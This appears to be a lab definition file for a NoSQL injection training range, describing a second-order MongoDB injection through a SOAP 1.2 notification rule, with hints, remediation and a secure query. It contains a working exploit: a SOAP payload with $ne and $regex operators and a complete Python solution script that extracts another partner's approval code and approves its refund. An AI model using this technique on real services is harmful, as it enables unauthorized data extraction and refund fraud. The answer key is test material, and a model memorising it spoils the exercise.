@@ -1,0 +1,176 @@
+# SOAP-INS-01: A notification rule that answers. Lab data for the NoSQLi Range academy.
+id: SOAP-INS-01
+order: 60
+title: A notification rule that answers
+category: soap-api
+technique: second-order
+api: soap
+api_entry: http://127.0.0.1:8680/soap/ReturnsService (WSDL /soap/ReturnsService?wsdl)
+difficulty: Insane
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-204
+  - CWE-1287
+chain_techniques:
+- second-order
+- boolean
+summary: 'A chain through two channels: SetNotificationRule (SOAP 1.2 binding only) stores the rule''s match as the partner kit''s mapper
+  reads it, operators included, and the partner portal applies the stored match after the partner scope to say whether it matches an
+  open return: yes or no.'
+scenario: Carriers get an email when a new return matches their notification rule, and the partner portal shows whether the rule matches
+  an open return. Key Accounts has a refund waiting for its 8-character approval code; ApproveRefund returns the refund's settlement
+  reference.
+objective: Approve the Key Accounts refund with its approval code.
+application:
+  feature: Partner returns service (SOAP 1.2) and the partner portal
+  route: 'Start from the shop: finding the way in is part of the lab'
+  vulnerable_parameter: rule/match (SetNotificationRule, stored) and its use in the portal
+  other_parameters:
+  - raNumber
+  - approvalCode
+  query_context: 'Stored match spread after the scope in return_auths.findOne({ status: "open", partner, ...match })'
+  start: /
+query:
+  vulnerable: 'db.return_auths.findOne({ status: "open", partner: "swiftship", ...{ partner: { $ne: "swiftship" }, refundApproval: {
+    $regex: "^K[A-M]" } } })'
+  secure: 'db.return_auths.findOne({ status: "open", partner: { $eq: "swiftship" } })   // the rule matches status and reason only,
+    as text'
+learning_objectives:
+- 'Compare a service''s bindings: SOAP 1.2 may have operations the 1.1 binding lacks.'
+- Store a payload in one channel and trigger it in another (second order).
+- Turn a yes/no on a page into an extraction loop.
+prerequisites:
+- SOAP-05 and SEC-02 help.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: swiftship
+  password: Swiftship-2026
+  role: Carrier partner Swiftship Couriers (you; WS-Security UsernameToken)
+completion:
+  rule: target_documents_returned
+  condition: ApproveRefund approved the Key Accounts refund with its approval code.
+  evidence: The shop reports the return it approved; the validator compares it with the Key Accounts refund.
+reset:
+  procedure: Rebuilds nm2_lab_soapins01 with a new approval code and settlement reference. Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/soap-returns.js (region NM2:SOAP-INS-01 secure, saveRule, ruleMatches)
+  summary: A rule matches on status and reason, stored as plain strings; the portal compares them with $eq and sets the open status
+    and the partner scope after them.
+code:
+  region: NM2:SOAP-INS-01
+  vulnerable: services/shop/src/vulnerable/soapins01-notification-rule.js
+  secure: services/shop/src/features/soap-returns.js
+source_to_sink:
+- 'Way in: the Developers page links the returns service and the partner portal; in the WSDL, SetNotificationRule is on the SOAP 1.2
+  binding only.'
+- 'Step 1 (second-order, SOAP 1.2): SetNotificationRule stores rule/match as X.toObject() maps it, operators included.'
+- 'Step 2 (boolean, page): /partners/portal runs return_auths.findOne({ status: "open", partner, ...match }) and shows yes or no.'
+- 'Step 3 (SOAP): ApproveRefund with the recovered raNumber and approval code returns the settlement reference.'
+root_cause: Structured input is stored as it was mapped and later spread into a query after the scope; the page's yes/no turns it into
+  an oracle.
+remediation:
+- 'Validate rules when they are saved: known fields, text values.'
+- 'Build the query when the rule is used: $eq per field, scope set last.'
+- Give every binding the same operations and checks.
+hints:
+- Compare the SOAP 1.1 and SOAP 1.2 bindings in the WSDL.
+- Where does a rule you save show up again? Sign in to the partner portal with your partner account.
+- Store <partner op="ne">swiftship</partner><refundApproval op="regex">^A</refundApproval>, reload the portal, repeat.
+solution:
+  walkthrough:
+  - text: 'Copy the Cookie header of any NexaMart2 request in the browser where you launched the lab into $C (it binds your requests
+      to this lab instance). The WSDL''s SOAP 1.2 binding has one operation more than the 1.1 binding:'
+    code: 'curl -s -H "Cookie: $C" ''http://127.0.0.1:8680/soap/ReturnsService?wsdl'' | grep -B2 -A2 SetNotificationRule'
+  - text: 'Sign in to the partner portal (/partners/portal) as swiftship in the browser. Save a rule over SOAP 1.2 whose match is an
+      operator on another partner''s refund:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/soap+xml; charset=utf-8; action="urn:nexamart2:returns:2021#SetNotificationRule"' \
+        --data-binary '<soap:Envelope xmlns:soap="http://www.w3.org/2003/05/soap-envelope"><soap:Header><wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"><wsse:UsernameToken><wsse:Username>swiftship</wsse:Username><wsse:Password>Swiftship-2026</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header><soap:Body><SetNotificationRule xmlns="urn:nexamart2:returns:2021"><rule><name>probe</name><match><partner op="ne">swiftship</partner><refundApproval op="regex">^[A-M]</refundApproval></match></rule></SetNotificationRule></soap:Body></soap:Envelope>' \
+        http://127.0.0.1:8680/soap/ReturnsService
+  - text: 'Reload the portal: "matches an open return: yes" or "no" answers the stored question. Recover the RA number and the 8-character
+      approval code that way, then send ApproveRefund. The settlement reference comes back and the lab is solved; in the secure build
+      the rule is refused. The complete solution script:'
+    code: |-
+      # SOAP-INS-01 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+      from xml.sax.saxutils import escape
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      RS = "urn:nexamart2:returns:2021"
+      WSSE = "http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")  # the code alphabet (no I, O, 0 or 1)
+
+
+      def soap(op, body, header=None, ns=RS, path="/soap/ReturnsService", v12=False, user="swiftship", password="Swiftship-2026"):
+          if header is None:
+              header = (f'<wsse:Security xmlns:wsse="{WSSE}"><wsse:UsernameToken><wsse:Username>{user}</wsse:Username>'
+                        f'<wsse:Password>{password}</wsse:Password></wsse:UsernameToken></wsse:Security>')
+          env = "http://www.w3.org/2003/05/soap-envelope" if v12 else "http://schemas.xmlsoap.org/soap/envelope/"
+          xml = (f'<soap:Envelope xmlns:soap="{env}"><soap:Header>{header}</soap:Header>'
+                 f'<soap:Body><{op} xmlns="{ns}">{body}</{op}></soap:Body></soap:Envelope>')
+          if v12:
+              headers = {"Content-Type": f'application/soap+xml; charset=utf-8; action="{ns}#{op}"'}
+          else:
+              headers = {"Content-Type": "text/xml; charset=utf-8", "SOAPAction": f'"{ns}#{op}"'}
+          return s.post(SHOP + path, data=xml.encode(), headers=headers)
+
+
+      def fault(r):
+          return "Fault>" in r.text
+
+
+      # The partner portal shows whether your notification rule matches an open return: sign in there.
+      page = s.get(SHOP + "/partners/portal").text
+      csrf = re.search(r'name="csrf-token" content="([^"]+)"', page).group(1)
+      if "rule-matches" not in s.post(SHOP + "/partners/portal", data={"username": "swiftship", "password": "Swiftship-2026", "_csrf": csrf}).text \
+              and "Notification rule" not in s.get(SHOP + "/partners/portal").text:
+          sys.exit("portal sign-in failed")
+
+
+      def matches(match):  # SetNotificationRule (SOAP 1.2 only) stores the mapped match, operators included
+          r = soap("SetNotificationRule", f"<rule><name>probe</name><match>{match}</match></rule>", v12=True)
+          if "<saved>true</saved>" not in r.text:
+              sys.exit("the rule was not saved: " + r.text[:300])
+          m = re.search(r'id="rule-matches">(yes|no)<', s.get(SHOP + "/partners/portal").text)
+          if not m:
+              sys.exit("the portal did not show the rule")
+          return m.group(1) == "yes"
+
+
+      BASE = '<partner op="ne">swiftship</partner><refundApproval op="regex">^[A-Z2-9]{8}$</refundApproval>'
+      if not matches(BASE):
+          sys.exit("no open refund of another partner matched")
+      ra = "RA-"
+      while len(ra) < 9:
+          digits = "0123456789"
+          while len(digits) > 1:
+              half = digits[: len(digits) // 2]
+              digits = half if matches(BASE + f'<raNumber op="regex">^{ra}[{half}]</raNumber>') else digits[len(digits) // 2:]
+          ra += digits[0]
+      code = ""
+      while len(code) < 8:
+          cands = A
+          while len(cands) > 1:
+              half = cands[: len(cands) // 2]
+              probe = f'<partner op="ne">swiftship</partner><raNumber>{ra}</raNumber><refundApproval op="regex">^{code}[{"".join(half)}]</refundApproval>'
+              cands = half if matches(probe) else cands[len(cands) // 2:]
+          code += cands[0]
+      r = soap("ApproveRefund", f"<raNumber>{ra}</raNumber><approvalCode>{code}</approvalCode>")
+      ref = re.search(r"<settlementRef>([^<]+)</settlementRef>", r.text)
+      print(ra, code, ref.group(1) if ref else r.text[:300])
+      if not ref:
+          sys.exit("the refund was not approved")
+database_notes: The stored match is a plain document with $-keys inside it; MongoDB 5.0+ stores such field names. When it is spread
+  into the filter they become operators again, after the partner scope.
+regression_test: tests/e2e/test_labs.py::test_exploit[SOAP-INS-01-vulnerable]
